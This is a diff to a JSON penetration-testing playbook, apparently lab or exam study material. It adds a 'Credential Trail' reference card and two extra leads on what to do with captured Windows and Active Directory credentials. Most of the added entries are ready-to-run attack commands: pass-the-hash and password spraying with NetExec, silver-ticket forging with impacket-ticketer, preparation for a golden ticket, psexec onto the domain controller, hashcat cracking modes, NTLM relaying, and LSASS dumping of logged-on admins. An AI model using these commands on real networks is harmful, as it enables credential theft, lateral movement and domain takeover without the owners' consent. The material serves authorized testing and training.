@@ -29197,6 +29197,13 @@
     "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"
    },
    {
+    "see": "Service account NT hash (LSASS), password unknown",
+    "then": "Pass it like a user - it is usually admin on the host its service runs on. A silver ticket covers its own service",
+    "next": "v3-ad-15",
+    "group": "Next host",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"
+   },
+   {
     "see": "Cached domain logon (DCC2, $DCC2$10240#...)",
     "then": "Cannot be passed. Cracks in minutes on rockyou or it is not the path - cap the time",
     "next": "v3-ref-4",
@@ -29244,6 +29251,13 @@
     "next": "v4-ad-12-services",
     "group": "Next host",
     "cmd": "impacket-mssqlclient '<USER>':'<PASS>'@$IP"
+   },
+   {
+    "see": "A privileged user is logged on to another host you can admin",
+    "then": "Nothing useful here, but their credential is in LSASS there. Go and dump that host",
+    "next": "v3-adx-6",
+    "group": "Next host",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --loggedon-users"
    },
    {
     "see": "A second network interface on this host",
@@ -29593,6 +29607,242 @@
    }
   ],
   "priority": 3
+ },
+ {
+  "phase": "Reference: Credential Trail",
+  "kind": "reference",
+  "env": "kali",
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://www.netexec.wiki/"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "links": [
+   {
+    "label": "The Hacker Recipes – credential dumping",
+    "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/"
+   }
+  ],
+  "id": "v10-ref-credtrail-hold",
+  "title": "4 · By what you hold: hash, password, ticket - and whose it is",
+  "description": "The same trail from the other side. Pick the kind of credential, find whose it is: the row says what it can do, the command that proves it, and the card that follows.",
+  "objective": "Answer 'I have a hash for a service account - now what?' in one lookup, for every kind of credential and owner.",
+  "commands": [
+   {
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --rid-brute",
+    "explanation": "Kali. Who owns what: every domain user, group and computer name, to tell a service account from a person and build users.txt"
+   },
+   {
+    "cmd": "hashid2 '<HASH>'",
+    "explanation": "Kali. Not sure what kind of hash it is: name the format first, then find its row"
+   }
+  ],
+  "expected": "Three things decide the use of a credential: its kind (passable hash, password, crack-only hash, ticket), its owner (local, domain, service, machine, admin) and where it came from.",
+  "interpretation": "NT hashes pass; everything under Crack-only must be cracked first, and a hash that does not fall to rockyou is usually not the path. A local account works on other hosts only when the same password was set there. No credential is still an identity: a service shell has SeImpersonate, and SYSTEM is the computer account.",
+  "leads": [
+   {
+    "see": "Local Administrator (RID 500)",
+    "then": "Pass it to every host. Pwn3d! elsewhere = shared local password: dump that host",
+    "next": "v3-ad-6",
+    "group": "NT hash",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' --local-auth --continue-on-success"
+   },
+   {
+    "see": "Local user in Administrators, not the built-in Administrator",
+    "then": "Remote UAC strips its admin over SMB, so no Pwn3d! does not mean no rights. WinRM and RDP still work; crack it too",
+    "next": "v3-ad-6",
+    "group": "NT hash",
+    "cmd": "nxc winrm $ALL_IPS -u '<USER>' -p '<PASS>' --local-auth --continue-on-success"
+   },
+   {
+    "see": "Local user, not an admin",
+    "then": "Low value as a hash. Crack it: the password is what gets reused, by a domain user or on another host",
+    "next": "v3-ref-4",
+    "group": "NT hash",
+    "cmd": "hashcat -m 1000 nt.hash /usr/share/wordlists/rockyou.txt"
+   },
+   {
+    "see": "Domain user",
+    "then": "Pass it everywhere. Pwn3d! names the next host; only [+] = run the Always first checks as this user",
+    "next": "v3-ad-newcred-loop",
+    "group": "NT hash",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"
+   },
+   {
+    "see": "Service account (has an SPN), password unknown",
+    "then": "Pass it like a user - service accounts are usually admin on their own host. For its own service you can also forge a silver ticket as Administrator",
+    "next": "v3-ad-15",
+    "group": "NT hash",
+    "cmd": "impacket-ticketer -nthash '<NTHASH>' -domain-sid '<DOMAIN_SID>' -domain '<DOMAIN>' -spn MSSQLSvc/'<HOST>':1433 Administrator"
+   },
+   {
+    "see": "Machine account (NAME$)",
+    "then": "A valid domain identity: collect BloodHound with it. A silver ticket for cifs on that same computer makes you admin on it again",
+    "next": "v3-ad-15",
+    "group": "NT hash",
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"
+   },
+   {
+    "see": "Domain Admin",
+    "then": "Finished. A shell on the DC, then every proof",
+    "next": "v4-ad-takeover",
+    "group": "NT hash",
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP"
+   },
+   {
+    "see": "krbtgt",
+    "then": "You already own the domain. A golden ticket reaches every host as any user: read the domain SID with this, then forge it to collect the proofs",
+    "next": "v3-ad-15",
+    "group": "NT hash",
+    "cmd": "impacket-lookupsid '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP 0"
+   },
+   {
+    "see": "Local Administrator or another local user",
+    "then": "Local login on every host, then on the box itself with RunasCs when there is no remote door",
+    "next": "v3-sa-41",
+    "group": "Password",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' --local-auth --continue-on-success"
+   },
+   {
+    "see": "Domain user",
+    "then": "Every host and protocol. Then the Always first checks as this user",
+    "next": "v3-ad-newcred-loop",
+    "group": "Password",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"
+   },
+   {
+    "see": "Service account",
+    "then": "Its own service first - MSSQL, then the host it runs on. Check its groups and BloodHound rights",
+    "next": "v3-ad-newcred-loop",
+    "group": "Password",
+    "cmd": "nxc mssql $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"
+   },
+   {
+    "see": "Owner unknown (found in a file, a script, a share)",
+    "then": "Spray the password over the whole user list, as domain and as local. One hit names the owner",
+    "next": "v3-ad-5",
+    "group": "Password",
+    "cmd": "nxc smb $DC_IP -u users.txt -p '<PASS>' -d '<DOMAIN>' --continue-on-success"
+   },
+   {
+    "see": "Any password you already used for one account",
+    "then": "People and admins reuse. Try it for every other user, and for Administrator",
+    "next": "v3-ad-5",
+    "group": "Password",
+    "cmd": "nxc smb $ALL_IPS -u users.txt -p '<PASS>' --local-auth --continue-on-success"
+   },
+   {
+    "see": "A user on a Linux host",
+    "then": "SSH on every host that has it, then su to the other users and sudo -l",
+    "next": "v3-sa-postlinux",
+    "group": "Password",
+    "cmd": "ssh '<USER>'@$IP"
+   },
+   {
+    "see": "A web application or database account",
+    "then": "Not a login by itself. Try the password for the OS and domain user of the same name",
+    "next": "v3-ad-5",
+    "group": "Password",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"
+   },
+   {
+    "see": "Cached domain logon (DCC2, $DCC2$10240#...)",
+    "then": "Cannot be passed. Slow to crack: rockyou once, then stop",
+    "next": "v3-ref-4",
+    "group": "Crack-only hash",
+    "cmd": "hashcat -m 2100 dcc2.hash /usr/share/wordlists/rockyou.txt"
+   },
+   {
+    "see": "Kerberoast ($krb5tgs$23$...)",
+    "then": "Cracks on rockyou in minutes when it is the path. No crack after rockyou plus one rule = a red herring, move on",
+    "next": "v3-ad-3",
+    "group": "Crack-only hash",
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt"
+   },
+   {
+    "see": "AS-REP ($krb5asrep$23$...)",
+    "then": "Same rule as Kerberoast",
+    "next": "v3-ad-4",
+    "group": "Crack-only hash",
+    "cmd": "hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt"
+   },
+   {
+    "see": "Net-NTLMv2 (user::DOMAIN:...)",
+    "then": "Crack it, or relay it to a host without SMB signing. A machine account one will never crack: relay only",
+    "next": "v3-ad-6a",
+    "group": "Crack-only hash",
+    "cmd": "hashcat -m 5600 netntlmv2.txt /usr/share/wordlists/rockyou.txt"
+   },
+   {
+    "see": "Linux shadow ($6$, $y$)",
+    "then": "Crack, then try the password over SSH and for the domain user of the same name",
+    "next": "v3-ref-4",
+    "group": "Crack-only hash",
+    "cmd": "hashcat -m 1800 shadow.hash /usr/share/wordlists/rockyou.txt"
+   },
+   {
+    "see": "A protected file: KeePass, SSH key, zip, Office",
+    "then": "The matching *2john, then john. What is inside is the credential",
+    "next": "v3-pwd-files",
+    "group": "Crack-only hash",
+    "cmd": "keepass2john Database.kdbx > keepass.hash && john keepass.hash --wordlist=/usr/share/wordlists/rockyou.txt"
+   },
+   {
+    "see": "Kerberos ticket (.ccache, .kirbi)",
+    "then": "Use it as it is with -k. It expires in hours, so use it now",
+    "next": "v3-adx-0",
+    "group": "Ticket or key",
+    "cmd": "KRB5CCNAME=user.ccache nxc smb $DC_IP --use-kcache"
+   },
+   {
+    "see": "AES key (aes256-cts-hmac-sha1-96)",
+    "then": "Ask for a ticket with it when NTLM is refused",
+    "next": "v3-adx-0",
+    "group": "Ticket or key",
+    "cmd": "impacket-getTGT '<DOMAIN>'/'<USER>' -aesKey '<AESKEY>' -dc-ip $DC_IP"
+   },
+   {
+    "see": "SSH private key",
+    "then": "Try it for every user on every host with SSH. A passphrase prompt = crack it with ssh2john",
+    "next": "v6-exp-ssh",
+    "group": "Ticket or key",
+    "cmd": "ssh -i id_rsa '<USER>'@$IP"
+   },
+   {
+    "see": "Shell as IIS APPPOOL, MSSQL service, LOCAL SERVICE or NETWORK SERVICE",
+    "then": "No password to find. SeImpersonatePrivilege is the path: Potato to SYSTEM, then dump",
+    "next": "v3-sa-39",
+    "group": "Shell, no credential",
+    "cmd": "whoami /priv"
+   },
+   {
+    "see": "SYSTEM on a domain-joined host, no domain credential yet",
+    "then": "SYSTEM is the computer account on the network. The dump gives you credentials; the domain answers you as the computer meanwhile",
+    "next": "v3-sa-postwin",
+    "group": "Shell, no credential",
+    "cmd": "net user /domain"
+   },
+   {
+    "see": "Admin on a host where a privileged user is logged on",
+    "then": "Their credential is in LSASS right now. Dump LSASS on that host",
+    "next": "v3-adx-6",
+    "group": "Shell, no credential",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --loggedon-users"
+   },
+   {
+    "see": "root on a domain-joined Linux host",
+    "then": "Kerberos tickets in /tmp and the machine keytab are domain identities",
+    "next": "v3-adx-0",
+    "group": "Shell, no credential",
+    "cmd": "ls -la /tmp/krb5cc_* /etc/krb5.keytab"
+   }
+  ],
+  "priority": 4
  },
  {
   "id": "v3-ref-5",
